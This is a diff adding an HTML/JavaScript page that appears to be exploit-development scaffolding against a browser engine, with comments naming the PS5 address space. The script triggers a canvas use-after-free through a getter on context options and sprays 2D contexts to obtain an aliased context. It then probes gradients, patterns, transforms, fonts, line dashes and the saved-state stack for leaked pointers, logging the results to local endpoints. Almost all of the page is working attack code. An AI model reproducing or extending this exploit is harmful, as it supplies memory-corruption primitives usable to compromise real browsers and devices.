@@ -1,0 +1,224 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S10G</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:14px;margin-top:10px"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){document.getElementById("s").textContent=s;}
+var BB=new ArrayBuffer(8),FF=new Float64Array(BB),UU=new Uint8Array(BB);
+function hex64(f){FF[0]=f;var h="";for(var i=7;i>=0;i--)h+=("0"+UU[i].toString(16)).slice(-2);return "0x"+h;}
+
+function makeUAF(){
+  var c=document.createElement("canvas");c.width=1;c.height=1;
+  var d=null,o={};
+  Object.defineProperty(o,"alpha",{get:function(){d=c.getContext("2d");return true;}});
+  c.getContext("bitmaprenderer",o);
+  return d;
+}
+
+function go(){
+document.getElementById("b").style.display="none";
+S("running...");
+L("=== S10G: Gradient Pointer Leak via Canvas UAF ===");
+
+// Phase 1: Canvas UAF + alias
+var d = makeUAF();
+if(!d){L("UAF fail");S("fail");return;}
+
+var canvases=[];
+for(var i=0;i<50;i++){
+  var cc=document.createElement("canvas");cc.width=4;cc.height=4;
+  cc.getContext("2d");
+  canvases.push(cc);
+}
+L("P1: sprayed 50 ctx2d");
+
+d.lineWidth=7331.7331;
+var aliasIdx=-1;
+for(var i=0;i<canvases.length;i++){
+  var ctx=canvases[i].getContext("2d");
+  if(ctx && ctx.lineWidth>7331 && ctx.lineWidth<7332){aliasIdx=i;break;}
+}
+if(aliasIdx<0){L("P1: no alias");S("no alias");return;}
+var alias=canvases[aliasIdx].getContext("2d");
+L("P1: alias at "+aliasIdx);
+
+// Phase 2: Set gradient through alias, read ALL fields through d
+L("--- P2: Gradient via alias ---");
+var grad=alias.createLinearGradient(0,0,100,0);
+grad.addColorStop(0,"red");
+grad.addColorStop(1,"blue");
+alias.fillStyle=grad;
+alias.strokeStyle=grad;
+L("P2: set fillStyle+strokeStyle to gradient via alias");
+
+// Read through d — does it return gradient object or something else?
+var fs=d.fillStyle;
+var ss=d.strokeStyle;
+L("P2: d.fillStyle type="+typeof fs+" val="+(typeof fs==="string"?fs:"[object]"));
+L("P2: d.strokeStyle type="+typeof ss+" val="+(typeof ss==="string"?ss:"[object]"));
+
+// Check if the gradient objects are the same as what we set
+L("P2: fillStyle===grad? "+(fs===grad));
+L("P2: strokeStyle===grad? "+(ss===grad));
+
+// Phase 3: Set gradient through alias, then write numeric values through d
+// to stomp the gradient pointer, then read back through alias
+L("--- P3: Stomp gradient pointer ---");
+
+// First, what's the default fillStyle/strokeStyle value?
+alias.fillStyle=grad; // set gradient
+L("P3: alias.fillStyle set to gradient");
+
+// Through d, set fillStyle to a COLOR — this should overwrite the gradient pointer
+d.fillStyle="#AABBCC";
+L("P3: d.fillStyle set to #AABBCC");
+
+// Read through alias — is it now a color or still gradient?
+var fs2=alias.fillStyle;
+L("P3: alias.fillStyle type="+typeof fs2+" val="+(typeof fs2==="string"?fs2:"[object]"));
+
+// Through d, set fillStyle back to gradient
+d.fillStyle=grad;
+L("P3: d.fillStyle set to gradient");
+
+// Through alias, set to a DIFFERENT color
+alias.fillStyle="#112233";
+L("P3: alias.fillStyle set to #112233");
+
+// Through d, read — should be the color
+var fs3=d.fillStyle;
+L("P3: d.fillStyle = "+(typeof fs3==="string"?fs3:"[object]"));
+
+// Phase 4: Write transform through one, read through other
+// We know transform = 6 doubles = 48 bytes at some offset in State
+// Try setting specific byte patterns that could be pointer-like
+L("--- P4: Transform + state memory probe ---");
+
+// Set transform to values that look like heap pointers in PS5 address space
+// PS5 heap is typically in 0x0000008XXXXXXXXX range (ASLR'd)
+// Let's write specific patterns through transform and see if other fields change
+alias.setTransform(1,0,0,1,0,0); // reset
+
+// Save state, modify, check
+alias.save();
+alias.setTransform(1.5,2.5,3.5,4.5,5.5,6.5);
+alias.lineWidth=42;
+alias.miterLimit=99;
+
+// Read ALL through d
+L("P4: after alias changes:");
+L("P4: d.lineWidth="+d.lineWidth);
+L("P4: d.miterLimit="+d.miterLimit);
+var xf=d.getTransform();
+L("P4: transform a="+xf.a+" b="+xf.b+" c="+xf.c+" d="+xf.d+" e="+xf.e+" f="+xf.f);
+
+// Restore and check
+alias.restore();
+L("P4: after restore:");
+L("P4: d.lineWidth="+d.lineWidth);
+L("P4: d.miterLimit="+d.miterLimit);
+var xf2=d.getTransform();
+L("P4: transform a="+xf2.a);
+
+// Phase 5: Pattern objects (might store pointer differently)
+L("--- P5: Pattern pointer ---");
+try{
+  var pcanvas=document.createElement("canvas");pcanvas.width=2;pcanvas.height=2;
+  var pctx=pcanvas.getContext("2d");
+  pctx.fillStyle="red";pctx.fillRect(0,0,2,2);
+  var pat=alias.createPattern(pcanvas,"repeat");
+  alias.fillStyle=pat;
+  L("P5: alias.fillStyle set to pattern");
+  var fp=d.fillStyle;
+  L("P5: d.fillStyle type="+typeof fp+" val="+(typeof fp==="string"?fp:"[object]"));
+  L("P5: fillStyle===pat? "+(fp===pat));
+}catch(e){L("P5: err: "+e.message);}
+
+// Phase 6: ImageData — read canvas pixels, check for stale data
+L("--- P6: ImageData probe ---");
+try{
+  // The alias canvas was created with 4x4 size
+  // Through d, draw something then read pixels
+  d.fillStyle="#FF0000";
+  d.fillRect(0,0,4,4);
+  var idata=d.getImageData(0,0,4,4);
+  var pix=idata.data;
+  L("P6: pixels[0-3]="+pix[0]+","+pix[1]+","+pix[2]+","+pix[3]);
+  L("P6: total pixels="+pix.length);
+
+  // Check if reading ImageData gives us pointer-like values
+  for(var i=0;i<pix.length;i+=4){
+    if(pix[i]!==255 || pix[i+1]!==0 || pix[i+2]!==0 || pix[i+3]!==255){
+      L("P6: unexpected pixel at "+i+": "+pix[i]+","+pix[i+1]+","+pix[i+2]+","+pix[i+3]);
+    }
+  }
+  L("P6: all pixels as expected (red)");
+}catch(e){L("P6: err: "+e.message);}
+
+// Phase 7: font string — set complex font, read back
+// Font parsing involves FontCascade which has code pointers
+L("--- P7: Font pointer probe ---");
+try{
+  alias.font="bold italic 24px serif";
+  var f=d.font;
+  L("P7: d.font='"+f+"'");
+
+  // Set unusual font string
+  alias.font="900 48px 'Times New Roman', Georgia, serif";
+  var f2=d.font;
+  L("P7: d.font='"+f2+"'");
+}catch(e){L("P7: err: "+e.message);}
+
+// Phase 8: lineDash — this sets an internal Vector<float>
+// The vector has a pointer to backing store
+L("--- P8: lineDash vector ---");
+try{
+  alias.setLineDash([5,3,5,3,5,3,5,3]);
+  var ld=d.getLineDash();
+  L("P8: d.getLineDash()=["+ld.join(",")+"]");
+  L("P8: length="+ld.length);
+
+  // Set many dashes to force vector reallocation
+  var bigDash=[];
+  for(var i=0;i<64;i++) bigDash.push(i+1);
+  alias.setLineDash(bigDash);
+  var ld2=d.getLineDash();
+  L("P8: big dash length="+ld2.length+" first="+ld2[0]+" last="+ld2[ld2.length-1]);
+}catch(e){L("P8: err: "+e.message);}
+
+// Phase 9: save() many times to grow state stack
+// then dump fields looking for stale pointers
+L("--- P9: State stack growth ---");
+try{
+  for(var i=0;i<20;i++){
+    alias.save();
+    alias.lineWidth=1000+i;
+    alias.setTransform(i+0.1, i+0.2, i+0.3, i+0.4, i+0.5, i+0.6);
+  }
+  L("P9: saved 20 states");
+
+  // Now read through d
+  L("P9: d.lineWidth="+d.lineWidth+" (should be 1019)");
+
+  // Pop states one by one, check for unexpected values
+  for(var i=19;i>=0;i--){
+    alias.restore();
+    var lw=d.lineWidth;
+    var xf=d.getTransform();
+    if(i===19 || i===10 || i===0){
+      L("P9: after restore #"+i+": lineWidth="+lw+" a="+hex64(xf.a));
+    }
+  }
+  L("P9: all restored, lineWidth="+d.lineWidth);
+}catch(e){L("P9: err: "+e.message);}
+
+S("done");
+L("=== S10G DONE ===");
+try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s10g"}');}catch(e){}
+}
+</script>
+</body>
+</html>
